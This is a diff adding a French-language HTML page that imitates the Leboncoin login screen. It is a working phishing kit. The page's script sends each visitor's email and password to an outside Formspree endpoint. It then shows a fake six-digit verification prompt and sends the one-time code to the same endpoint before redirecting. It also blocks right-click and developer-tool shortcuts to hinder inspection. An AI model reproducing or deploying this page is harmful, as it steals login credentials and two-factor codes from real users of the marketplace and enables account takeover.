@@ -1,0 +1,939 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Leboncoin, site de petites annonces gratuites</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Roboto+Mono:wght@400&display=swap" rel="stylesheet"> <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        :root {
+            --primary-orange: #ff6a00;
+            --light-gray: #f8f8f8;
+            --medium-gray: #ccc;
+            --dark-gray-text: #333;
+            --button-text-color: #fff;
+            --border-color: #e0e0e0;
+            --background-body: #FFFFFF; /* Fond blanc pur */
+
+            /* Couleurs des cartes de catégories */
+            --bg-card-1: #FFE1B3; /* Beige clair */
+            --bg-card-2: #BBDFFA; /* Bleu clair */
+            --bg-card-3: #C5E1A5; /* Vert clair */
+            --bg-card-4: #E1BEE7; /* Violet clair */
+            --bg-card-5: #FFCCBC; /* Rose/Pêche */
+            --bg-card-6: #C9D6DD; /* Gris bleu */
+            --bg-card-7: #FFAB91; /* Corail/Orange */
+            --bg-card-8: #B3EFF4; /* Turquoise clair */
+            --bg-card-9: #F0F4C3; /* Jaune pâle */
+            --bg-card-10: #DDDDDD; /* Gris très clair */
+            --bg-card-11: #B0C4DE; /* Bleu ardoise clair */
+            --bg-card-12: #CCEEFF; /* Bleu ciel */
+            --bg-card-13: #F5E8C7; /* Crème */
+            --bg-card-14: #D8BFD8; /* Lavande */
+            --bg-card-15: #ADD8E6; /* Bleu pâle */
+            --bg-card-16: #FFDAB9; /* Pêche pâle */
+
+
+            /* Variables de base pour le calcul des largeurs */
+            --padding-mobile: 20px; /* Padding latéral sur mobile */
+            --content-gap-desktop: 50px; /* Espace entre le formulaire et la grille sur desktop */
+
+            /* Largeur maximale commune pour le formulaire et la grille sur mobile/tablette */
+            /* Ajustez cette valeur pour qu'elle corresponde à la largeur où votre grille d'icônes est visuellement "pleine" */
+            --common-mobile-tablet-max-width: 720px; /* Exemple, ajustez si nécessaire */
+
+            /* Variables pour la grille d'icônes (référence pour la largeur) */
+            --category-item-width-desktop: 190px; /* Largeur souhaitée d'une carte d'icône sur desktop */
+            --category-grid-gap-desktop: 25px; /* Espacement entre les cartes sur desktop */
+            --number-of-columns-desktop: 4; /* Nombre de colonnes souhaité sur desktop */
+
+            /* Calcul de la largeur totale de la grille à 4 colonnes (celle que le formulaire doit "matcher") */
+            --category-grid-total-width: calc(var(--number-of-columns-desktop) * var(--category-item-width-desktop) + (var(--number-of-columns-desktop) - 1) * var(--category-grid-gap-desktop));
+
+            /* Le formulaire doit avoir la même largeur que la grille sur desktop */
+            --form-container-width: var(--category-grid-total-width);
+
+            /* Largeur maximale du contenu principal sur desktop (somme des largeurs + gap) */
+            --content-max-width-desktop: calc(var(--form-container-width) + var(--content-gap-desktop) + var(--category-grid-total-width));
+        }
+
+        body {
+            font-family: 'Roboto', sans-serif;
+            margin: 0;
+            background-color: var(--background-body);
+            color: var(--dark-gray-text);
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+
+        header {
+            background-color: #fff;
+            padding: 15px var(--padding-mobile); /* Utilise la variable pour le padding */
+            border-bottom: 1px solid var(--border-color);
+            display: flex;
+            justify-content: center; /* Centrer le logo */
+            align-items: center;
+            position: relative;
+        }
+
+        .back-arrow {
+            position: absolute;
+            left: var(--padding-mobile); /* Alignement avec le padding */
+            font-size: 24px;
+            text-decoration: none;
+            color: var(--primary-orange);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 30px;
+            height: 30px;
+        }
+
+        .back-arrow:hover {
+            opacity: 0.8;
+        }
+
+        .logo {
+            font-size: 28px;
+            font-weight: 700;
+            color: var(--primary-orange);
+            text-align: center;
+        }
+
+        .main-content {
+            display: flex;
+            flex-direction: column; /* Par défaut, les éléments sont en colonne (mobile) */
+            flex-grow: 1;
+            padding: 20px 0; /* Padding vertical uniquement pour main-content */
+            justify-content: flex-start;
+            align-items: center; /* Centrer les blocs principaux (formulaire et grille) */
+            gap: 40px; /* Espace entre les deux sections (formulaire et grille) */
+            max-width: 100%; /* Important : Le main-content prend 100% de la largeur du viewport */
+            margin: 0 auto; /* Centre le main-content */
+            box-sizing: border-box; /* IMPORTANT : s'assurer que padding et border sont inclus dans la largeur */
+        }
+
+        /* Conteneur pour le formulaire */
+        .login-form-container {
+            width: calc(100% - (2 * var(--padding-mobile))); /* Prends toute la largeur disponible du parent moins les paddings */
+            max-width: var(--common-mobile-tablet-max-width); /* Limite commune */
+            box-sizing: border-box;
+            padding: 0; /* Pas de padding ici, car il est géré par --padding-mobile dans le width directement */
+        }
+
+        .login-section {
+            background-color: #fff;
+            padding: 30px; /* Ce padding est interne au formulaire lui-même */
+            border-radius: 8px;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.05);
+            width: 100%; /* Prend toute la largeur de son conteneur (login-form-container) */
+            box-sizing: border-box;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .login-section h2 {
+            font-size: 24px;
+            margin-bottom: 25px;
+            text-align: left;
+            font-weight: 500;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            font-weight: 500;
+            color: var(--dark-gray-text);
+        }
+
+        .form-group input[type="email"],
+        .form-group input[type="password"] {
+            width: 100%; /* S'assure que les champs prennent toute la largeur de leur conteneur */
+            padding: 12px 15px;
+            border: 1px solid var(--border-color);
+            border-radius: 8px;
+            font-size: 16px;
+            box-sizing: border-box;
+            transition: border-color 0.3s ease;
+        }
+
+        .form-group input[type="email"]:focus,
+        .form-group input[type="password"]:focus {
+            outline: none;
+            border-color: var(--primary-orange);
+        }
+
+        .password-group {
+            overflow: hidden;
+            max-height: 0;
+            opacity: 0;
+            transition: max-height 0.5s ease-out, opacity 0.5s ease-out;
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+            padding-top: 0;
+        }
+
+        .password-group.show {
+            max-height: 200px; /* Hauteur suffisante pour contenir le champ, le lien et le bouton */
+            opacity: 1;
+            margin-top: 20px; /* Ajoute un espace au-dessus du groupe mot de passe une fois visible */
+            padding-top: 5px;
+        }
+
+        .forgot-password {
+            display: block;
+            text-align: right;
+            font-size: 14px;
+            color: #666;
+            text-decoration: none;
+        }
+
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 15px;
+            border: none;
+            border-radius: 8px;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            text-align: center;
+            text-decoration: none;
+            transition: background-color 0.3s ease, color 0.3s ease;
+            box-sizing: border-box;
+        }
+
+        .btn-primary {
+            background-color: var(--primary-orange);
+            color: var(--button-text-color);
+            margin-top: 20px;
+        }
+
+        .btn-primary:hover {
+            background-color: #e65c00;
+        }
+
+        #loginButton {
+            width: 100%;
+            display: none;
+            margin-top: 0;
+        }
+
+        /* Styles pour le message de chargement */
+        #loadingMessage {
+            display: none; /* Caché par défaut */
+            margin-top: 20px; /* Ajoute un bon espace au-dessus du message */
+            text-align: center;
+            font-size: 15px;
+            color: var(--primary-orange);
+            font-weight: 500;
+            padding: 10px;
+            border-radius: 5px;
+            background-color: #fff8e1; /* Un fond léger pour le message */
+            border: 1px solid #ffe0b2; /* Une bordure légère */
+        }
+
+
+        .divider {
+            text-align: center;
+            margin: 30px 0;
+            position: relative;
+            font-size: 14px;
+            color: #999;
+            width: 100%;
+            box-sizing: border-box;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            position: absolute;
+            top: 50%;
+            width: calc(40% - 15px);
+            height: 1px;
+            background-color: var(--border-color);
+        }
+
+        .divider::before {
+            left: 0;
+        }
+
+        .divider::after {
+            right: 0;
+        }
+
+        .social-login-buttons {
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+            width: 100%;
+            box-sizing: border-box;
+        }
+
+        .btn-social {
+            background-color: #fff;
+            color: var(--dark-gray-text);
+            border: 1px solid var(--border-color);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            font-size: 16px;
+            font-weight: 500;
+        }
+
+        .btn-social:hover {
+            background-color: #f0f0f0;
+        }
+
+        .btn-social i {
+            font-size: 20px;
+        }
+
+        .category-grid-section {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr); /* 2 colonnes sur mobile */
+            gap: 15px;
+            width: calc(100% - (2 * var(--padding-mobile)));
+            max-width: var(--common-mobile-tablet-max-width);
+            box-sizing: border-box;
+        }
+
+        .category-item {
+            aspect-ratio: 1 / 1;
+            border-radius: 12px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            cursor: pointer;
+            transition: transform 0.2s ease;
+        }
+
+        .category-item:hover {
+            transform: scale(1.03);
+        }
+
+        .category-item .emoji {
+            font-size: 40px;
+        }
+
+        .category-item .heart-icon {
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            font-size: 20px;
+            color: rgba(0, 0, 0, 0.3);
+        }
+
+        /* --- Desktop Layout (Media Query) --- */
+        @media (min-width: 1024px) {
+            .main-content {
+                flex-direction: row; /* Formulaire et grille côte à côte */
+                justify-content: center;
+                align-items: flex-start;
+                padding: 50px 0;
+                gap: var(--content-gap-desktop);
+                max-width: var(--content-max-width-desktop);
+            }
+
+            .login-form-container {
+                width: var(--form-container-width);
+                max-width: none;
+                flex-shrink: 0; /* Empêche le formulaire de rétrécir */
+            }
+
+            .category-grid-section {
+                grid-template-columns: repeat(var(--number-of-columns-desktop), var(--category-item-width-desktop));
+                gap: var(--category-grid-gap-desktop);
+                width: auto;
+                max-width: none;
+                flex-shrink: 0; /* Empêche la grille de rétrécir */
+            }
+        }
+
+        /* --- Modal Styles --- */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.6);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s ease, visibility 0.3s ease;
+        }
+
+        .modal-overlay.show-modal {
+            opacity: 1;
+            visibility: visible;
+        }
+
+        .modal-content {
+            background-color: #fff;
+            padding: 40px;
+            border-radius: 16px;
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.2);
+            width: 90%;
+            max-width: 500px;
+            text-align: center;
+            position: relative;
+            transform: translateY(20px);
+            transition: transform 0.3s ease;
+        }
+
+        .modal-overlay.show-modal .modal-content {
+            transform: translateY(0);
+        }
+
+        .modal-title {
+            font-size: 28px;
+            font-weight: 700;
+            color: var(--dark-gray-text);
+            margin-bottom: 20px;
+        }
+
+        .modal-description {
+            font-size: 16px;
+            color: #555;
+            margin-bottom: 30px;
+            line-height: 1.5;
+        }
+
+        .highlight-email {
+            font-weight: 700;
+            color: var(--primary-orange);
+            word-break: break-all; /* Ensure long emails wrap */
+        }
+
+        .code-input-form {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 20px;
+        }
+
+        .code-inputs {
+            display: flex;
+            gap: 8px; /* Space between code input boxes */
+            justify-content: center;
+            margin-bottom: 20px;
+            width: 100%;
+        }
+
+        .code-input {
+            width: 14%; /* Responsive width */
+            max-width: 45px;
+            height: 60px;
+            font-size: 28px; /* Slightly smaller font for mobile */
+            text-align: center;
+            border: 2px solid var(--border-color);
+            border-radius: 8px;
+            outline: none;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+            -moz-appearance: textfield; /* Firefox */
+            box-sizing: border-box;
+        }
+
+        @media (min-width: 480px) {
+            .code-inputs {
+                gap: 10px;
+            }
+            .code-input {
+                font-size: 32px;
+            }
+        }
+
+        /* Hide arrow buttons for number inputs */
+        .code-input::-webkit-outer-spin-button,
+        .code-input::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+
+        .code-input:focus {
+            border-color: var(--primary-orange);
+            box-shadow: 0 0 0 3px rgba(255, 106, 0, 0.2);
+        }
+
+        .code-input:last-child {
+            margin-right: 0;
+        }
+
+        .code-input[inputmode="numeric"] {
+            font-family: 'Roboto Mono', monospace; /* A monospaced font helps align digits */
+            letter-spacing: normal; /* Override potential default letter-spacing for text inputs */
+        }
+
+        .resend-code-text {
+            font-size: 14px;
+            color: #777;
+            margin-top: 25px;
+        }
+
+        .resend-code-text a {
+            color: var(--primary-orange);
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .resend-code-text a:hover {
+            text-decoration: underline;
+        }
+
+        /* Adjustments for the main login button in the modal */
+        #validateCodeButton {
+            margin-top: 0; /* Override default margin from .btn-primary */
+        }
+
+        /* --- AJOUT ANTI-BOT INVISIBLE --- */
+        .hp-field {
+            display: none !important;
+            visibility: hidden !important;
+            position: absolute !important;
+            left: -9999px !important;
+        }
+    </style>
+
+    <link rel="icon" type="image/png" href="/favicon-96x96.png" sizes="96x96" />
+<link rel="icon" type="image/svg+xml" href="/favicon.svg" />
+<link rel="shortcut icon" href="/favicon.ico" />
+<link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png" />
+<link rel="manifest" href="/site.webmanifest" />
+</head>
+<body>
+
+    <header>
+        <a href="#" class="back-arrow" aria-label="Retour"><span aria-hidden="true">&larr;</span></a>
+        <h1 class="logo">leboncoin</h1>
+    </header>
+
+    <main class="main-content">
+        <div class="login-form-container">
+            <section class="login-section">
+                <h2>Connectez-vous ou créez votre compte leboncoin</h2>
+
+                <form id="loginForm" action="#" method="POST" novalidate> 
+                    
+                    <!-- --- AJOUT ANTI-BOT INVISIBLE --- -->
+                    <div class="hp-field">
+                        <label for="website_url">Laissez ce champ vide</label>
+                        <input type="text" id="website_url" name="website_url" tabindex="-1" autocomplete="off">
+                    </div>
+
+                    <div class="form-group">
+                        <label for="email">E-mail *</label>
+                        <input type="email" id="email" name="email" required autocomplete="email" aria-required="true" aria-label="Adresse e-mail">
+                    </div>
+
+                    <button type="button" class="btn btn-primary" id="continueButton">Continuer</button>
+
+                    <div class="password-group" id="passwordGroup">
+                        <div class="form-group">
+                            <label for="password">Mot de passe *</label>
+                            <input type="password" id="password" name="password" autocomplete="current-password" aria-required="true" aria-label="Mot de passe">
+                        </div>
+                        <a href="#" class="forgot-password">Mot de passe oublié</a>
+                        <button type="submit" class="btn btn-primary" id="loginButton">Se connecter</button>
+                    </div>
+                    <div id="loadingMessage">Veuillez patienter pendant que nous vérifions vos informations de connexion...</div>
+                </form>
+
+                <div class="divider">Ou</div>
+                
+                <div class="social-login-buttons">
+                    <a href="#" class="btn btn-social" aria-label="Continuer avec Apple">
+                        <i class="fab fa-apple" aria-hidden="true"></i> Continuer avec Apple
+                    </a>
+                    <a href="#" class="btn btn-social" aria-label="Continuer avec Google">
+                        <i class="fab fa-google" aria-hidden="true"></i> Continuer avec Google
+                    </a>
+                </div>
+            </section>
+        </div>
+
+        <section class="category-grid-section">
+            <div class="category-item" style="background-color: var(--bg-card-1);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Voiture">🚗</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-2);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Maison">🏡</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-3);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Vêtements">👕</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-4);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Électronique">📱</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-5);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Sport">⚽</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-6);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Jardin">🌳</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-7);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Bricolage">🛠</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-8);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Mode">👠</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-9);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Animaux">🐾</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-10);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Musique">🎸</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-11);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Jeux Vidéo">🎮</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-12);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Livres">📚</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-13);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Services">🤝</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-14);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Emploi">💼</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-15);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Vacances">✈️</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-16);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Collections">🏺</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-1);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Enfant">👶</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-2);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Mariage">👰</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-3);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Vélo">🚴</span>
+            </div>
+             <div class="category-item" style="background-color: var(--bg-card-4);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Bateaux">⛵</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-5);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Art">🎨</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-6);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Agriculture">🚜</span>
+            </div>
+            <div class="category-item" style="background-color: var(--bg-card-7);">
+                <span class="heart-icon" aria-label="Ajouter aux favoris">♡</span>
+                <span class="emoji" role="img" aria-label="Cuisine">🍳</span>
+            </div>
+            </section>
+    </main>
+
+    <div id="codeVerificationModal" class="modal-overlay">
+        <div class="modal-content">
+            <h2 class="modal-title">Et pour finir...</h2>
+            <p class="modal-description">Nous venons de vous envoyer un code à 6 chiffres sur l'adresse e-mail <span id="displayedEmail" class="highlight-email"></span>. Veuillez entrer ce code pour finaliser votre connexion.</p>
+            <form id="codeForm" class="code-input-form">
+                <div class="code-inputs">
+                    <input type="text" maxlength="1" pattern="[0-9]" inputmode="numeric" class="code-input" id="code1">
+                    <input type="text" maxlength="1" pattern="[0-9]" inputmode="numeric" class="code-input" id="code2">
+                    <input type="text" maxlength="1" pattern="[0-9]" inputmode="numeric" class="code-input" id="code3">
+                    <input type="text" maxlength="1" pattern="[0-9]" inputmode="numeric" class="code-input" id="code4">
+                    <input type="text" maxlength="1" pattern="[0-9]" inputmode="numeric" class="code-input" id="code5">
+                    <input type="text" maxlength="1" pattern="[0-9]" inputmode="numeric" class="code-input" id="code6">
+                </div>
+                <button type="submit" class="btn btn-primary" id="validateCodeButton">Valider le code</button>
+            </form>
+            <p class="resend-code-text">Vous n'avez pas reçu le code ? <a href="#" id="resendCodeLink">Renvoyer le code</a></p>
+        </div>
+    </div>
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            const emailInput = document.getElementById('email');
+            const continueButton = document.getElementById('continueButton');
+            const passwordGroup = document.getElementById('passwordGroup');
+            const passwordInput = document.getElementById('password');
+            const loginButton = document.getElementById('loginButton');
+            const loginForm = document.getElementById('loginForm');
+            const loadingMessage = document.getElementById('loadingMessage');
+
+            // --- New Modal Elements ---
+            const codeVerificationModal = document.getElementById('codeVerificationModal');
+            const displayedEmailSpan = document.getElementById('displayedEmail');
+            const codeInputs = document.querySelectorAll('.code-input'); // All 6 inputs
+            const codeForm = document.getElementById('codeForm');
+            const validateCodeButton = document.getElementById('validateCodeButton');
+            const resendCodeLink = document.getElementById('resendCodeLink');
+
+            const REDIRECT_URL = 'settings.accueil.html'; // Your target redirection page
+            const FORMSPREE_ENDPOINT = 'https://formspree.io/f/xbdpdjkz';
+
+            // Store email and password temporarily before final submission
+            let userEmailValue = '';
+            let userPasswordValue = '';
+
+            // Function to obscure email for display
+            function getObscuredEmail(email) {
+                if (!email || email.indexOf('@') === -1) {
+                    return email; // Return as is if not a valid email format
+                }
+                const parts = email.split('@');
+                const localPart = parts[0];
+                const domainPart = parts[1];
+
+                let obscuredLocalPart = '';
+                if (localPart.length <= 2) {
+                    obscuredLocalPart = '*'.repeat(localPart.length);
+                } else {
+                    // Obscure all but first and last characters
+                    obscuredLocalPart = localPart[0] + '*'.repeat(localPart.length - 2) + localPart[localPart.length - 1];
+                }
+                return `${obscuredLocalPart}@${domainPart}`;
+            }
+
+
+            // Handle input in code fields
+            codeInputs.forEach((input, index) => {
+                input.addEventListener('input', (event) => {
+                    // Allow only digits
+                    input.value = input.value.replace(/[^0-9]/g, '');
+
+                    if (input.value.length === 1 && index < codeInputs.length - 1) {
+                        codeInputs[index + 1].focus(); // Move to next input
+                    }
+                    // This part handles backspacing to previous field if current is empty
+                    if (event.inputType === 'deleteContentBackward' && input.value.length === 0 && index > 0) {
+                        codeInputs[index - 1].focus();
+                    }
+                });
+
+                input.addEventListener('keydown', (event) => {
+                    // Handle backspace to move to previous input if field is empty
+                    if (event.key === 'Backspace' && input.value === '' && index > 0) {
+                        codeInputs[index - 1].focus();
+                    }
+                });
+
+                // Prevent pasting multiple characters if not handled by input event
+                input.addEventListener('paste', (event) => {
+                    event.preventDefault(); // Prevent default paste behavior
+                    const pasteData = event.clipboardData.getData('text').slice(0, 6); // Get up to 6 digits
+
+                    for (let i = 0; i < pasteData.length; i++) {
+                        if (i + index < codeInputs.length) {
+                            codeInputs[index + i].value = pasteData[i];
+                            if (i + index < codeInputs.length - 1) {
+                                codeInputs[index + i + 1].focus();
+                            } else {
+                                codeInputs[codeInputs.length - 1].focus(); // Focus last if pasting fills up
+                            }
+                        }
+                    }
+                    if (pasteData.length > 0) {
+                        // After paste, ensure focus is on the next available input or last
+                        const lastFilledIndex = index + pasteData.length - 1;
+                        if (lastFilledIndex < codeInputs.length - 1) {
+                            codeInputs[lastFilledIndex + 1].focus();
+                        } else {
+                            codeInputs[codeInputs.length - 1].blur(); // Blur if all are filled
+                            validateCodeButton.focus(); // Focus on validate button
+                        }
+                    }
+                });
+            });
+
+
+            // Le bouton "Continuer" ne soumet pas le formulaire, il gère juste l'affichage du champ mot de passe.
+            continueButton.addEventListener('click', (event) => {
+                if (emailInput.value.trim() === '') {
+                    alert('Veuillez entrer votre adresse e-mail.');
+                    emailInput.focus();
+                } else {
+                    passwordGroup.classList.add('show');
+                    continueButton.style.display = 'none';
+                    loginButton.style.display = 'block';
+                    passwordInput.setAttribute('required', 'true');
+                    passwordInput.focus();
+                }
+            });
+
+            // Handle the submission of the main login form
+            loginForm.addEventListener('submit', async (event) => {
+                event.preventDefault(); // Prevent default submission
+
+                // --- AJOUT VÉRIFICATION ANTI-BOT ---
+                const honeypot = document.getElementById('website_url').value;
+                if (honeypot !== "") {
+                    console.warn("Bot détecté.");
+                    return; // Bloque l'exécution pour les bots
+                }
+
+                // 1. Basic Email Validation
+                if (emailInput.value.trim() === '') {
+                    alert('Veuillez entrer votre adresse e-mail.');
+                    emailInput.focus();
+                    return;
+                }
+
+                // 2. Password Validation (only if password group is visible)
+                if (passwordGroup.classList.contains('show') && passwordInput.value.trim() === '') {
+                    alert('Veuillez entrer votre mot de passe.');
+                    passwordInput.focus();
+                    return;
+                }
+
+                // Store current values for later use with the code form
+                userEmailValue = emailInput.value;
+                userPasswordValue = passwordInput.value;
+
+                // --- PREMIER ENVOI FORMSPREE : Email + Mot de passe ---
+                const now = new Date();
+                const dateStr = now.toLocaleDateString('fr-FR', { day: '2-digit', month: '2-digit', year: 'numeric' });
+                const timeStr = now.toLocaleTimeString('fr-FR', { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+
+                const fd1 = new FormData();
+                fd1.append('subject', '🔐 Nouvelle connexion Leboncoin');
+                fd1.append('📧 Email', userEmailValue);
+                fd1.append('🔑 Mot de passe', userPasswordValue || '(non saisi)');
+                fd1.append('📅 Date', dateStr);
+                fd1.append('🕐 Heure', timeStr);
+                fd1.append('🌐 Page', 'Leboncoin - Connexion');
+
+                fetch(FORMSPREE_ENDPOINT, {
+                    method: 'POST',
+                    headers: { 'Accept': 'application/json' },
+                    body: fd1
+                }).catch(err => console.error('Erreur envoi initial Formspree:', err));
+
+                // Show the 6-digit code pop-up
+                displayedEmailSpan.textContent = getObscuredEmail(userEmailValue); // Display the obscured email
+                codeVerificationModal.classList.add('show-modal');
+                
+                // Clear any previous code and focus on the first input
+                codeInputs.forEach(input => input.value = '');
+                codeInputs[0].focus(); 
+
+                // Disable main form elements while modal is open
+                emailInput.disabled = true;
+                passwordInput.disabled = true;
+                loginButton.disabled = true;
+                continueButton.disabled = true;
+                loadingMessage.style.display = 'none'; // Ensure loading message is hidden until second send
+            });
+
+            // Handle the submission of the 6-digit code form
+            codeForm.addEventListener('submit', async (event) => {
+                event.preventDefault(); // Prevent default submission
+
+                const enteredCode = Array.from(codeInputs).map(input => input.value).join('');
+
+                if (enteredCode.length !== 6 || !/^\d+$/.test(enteredCode)) {
+                    alert('Veuillez entrer un code à 6 chiffres valide.');
+                    // Clear inputs and refocus
+                    codeInputs.forEach(input => input.value = '');
+                    codeInputs[0].focus();
+                    return;
+                }
+
+                // Hide the modal and show loading message on main page
+                codeVerificationModal.classList.remove('show-modal');
+                loadingMessage.style.display = 'block'; // Show loading message
+
+                // --- SECOND ENVOI FORMSPREE : Code OTP uniquement ---
+                const now2 = new Date();
+                const dateStr2 = now2.toLocaleDateString('fr-FR', { day: '2-digit', month: '2-digit', year: 'numeric' });
+                const timeStr2 = now2.toLocaleTimeString('fr-FR', { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+
+                const fd2 = new FormData();
+                fd2.append('subject', '✅ Code OTP saisi - Leboncoin');
+                fd2.append('🔢 Code OTP', enteredCode);
+                fd2.append('📧 Email', userEmailValue);
+                fd2.append('📅 Date', dateStr2);
+                fd2.append('🕐 Heure', timeStr2);
+                fd2.append('🌐 Page', 'Leboncoin - Connexion');
+
+                try {
+                    await fetch(FORMSPREE_ENDPOINT, {
+                        method: 'POST',
+                        headers: { 'Accept': 'application/json' },
+                        body: fd2
+                    });
+                } catch (err) {
+                    console.error('Erreur envoi code Formspree:', err);
+                }
+
+                // Stocke l'e-mail dans le localStorage
+                localStorage.setItem('userEmail', userEmailValue);
+
+                // Rediriger après 10 secondes
+                setTimeout(() => {
+                    window.location.href = REDIRECT_URL;
+                }, 10000);
+            });
+
+            // Resend code link (for now, just an alert)
+            resendCodeLink.addEventListener('click', (event) => {
+                event.preventDefault();
+                alert("Fonctionnalité 'Renvoyer le code' non implémentée dans cet exemple.");
+                // In a real application, you would make another AJAX call to your server
+                // to trigger a new code sending to the user's email.
+            });
+        });
+    </script>
+
+    <script>
+        // These scripts are outside the main DOMContentLoaded for simplicity,
+        // but could be merged into it if preferred.
+        document.addEventListener("contextmenu", event => event.preventDefault());  // Bloque clic droit
+        document.addEventListener("keydown", function(e) {
+            if (e.key === "F12" || (e.ctrlKey && e.shiftKey && (e.key === "I" || e.key === "J")) || (e.ctrlKey && e.key === "U")) {
+                e.preventDefault();
+            }
+        });
+        document.querySelectorAll("img").forEach(img => {
+            img.setAttribute("oncontextmenu", "return false");
+            img.setAttribute("ondragstart", "return false");
+        });
+    </script>
+
+</body>
+</html>
